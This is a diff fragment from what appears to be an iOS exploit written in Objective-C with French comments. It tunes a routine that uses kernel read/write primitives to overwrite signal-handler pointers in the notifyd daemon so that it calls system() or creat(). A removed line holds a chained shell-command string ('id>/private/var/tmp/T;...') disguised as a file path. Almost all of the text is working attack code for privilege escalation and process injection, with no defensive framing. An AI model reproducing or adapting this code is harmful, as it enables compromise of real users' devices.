@@ -2199,7 +2199,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // fichier de l'app.  Si /private/var/tmp/T apparait, system()
             // fonctionne dans notifyd et c'etait le motif glob qui
             // n'etait pas developpe ; sinon system() y est refuse.
-            NSString *cmdPath = @"id>/private/var/tmp/T;/var/mobile/*/*/*/*/tmp/zq7";
+            NSString *cmdPath = @"/private/var/tmp/T";
             NSError *werr = nil;
             BOOL wShort = [script writeToFile:scriptPath atomically:YES
                                       encoding:NSUTF8StringEncoding
@@ -2400,7 +2400,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // ---------- 4) l'armement ----------
             uint64_t actAddr = dp + 0x190 + (uint64_t)sig * 8;
             uint64_t trampAddr = dp + 0x190 + 0x100 + (uint64_t)sig * 8;
-            void *sy = dlsym(RTLD_DEFAULT, "system");
+            void *sy = dlsym(RTLD_DEFAULT, "creat");
             uint64_t systemAddr =
                 ((uint64_t)(uintptr_t)sy) & 0x7fffffffffULL;
             q40 = krw_transport_quiesce(3000);
@@ -2512,12 +2512,12 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             CFAbsoluteTime tWake = CFAbsoluteTimeGetCurrent();
             int nextPoll = 0;
             while (canInject &&
-                   CFAbsoluteTimeGetCurrent() - tWake < 90.0) {
+                   CFAbsoluteTimeGetCurrent() - tWake < 120.0) {
                 notify_post(wakeNames[wakeIndex++ % wakeCount]);
                 wakePosts++;
                 usleep(250000);
                 double elapsed = CFAbsoluteTimeGetCurrent() - tWake;
-                if (elapsed < (nextPoll + 1) * 45.0) continue;
+                if (elapsed < (nextPoll + 1) * 60.0) continue;
                 nextPoll++;
                 if (nextPoll > 2) break;
                 uint64_t chk = 0;
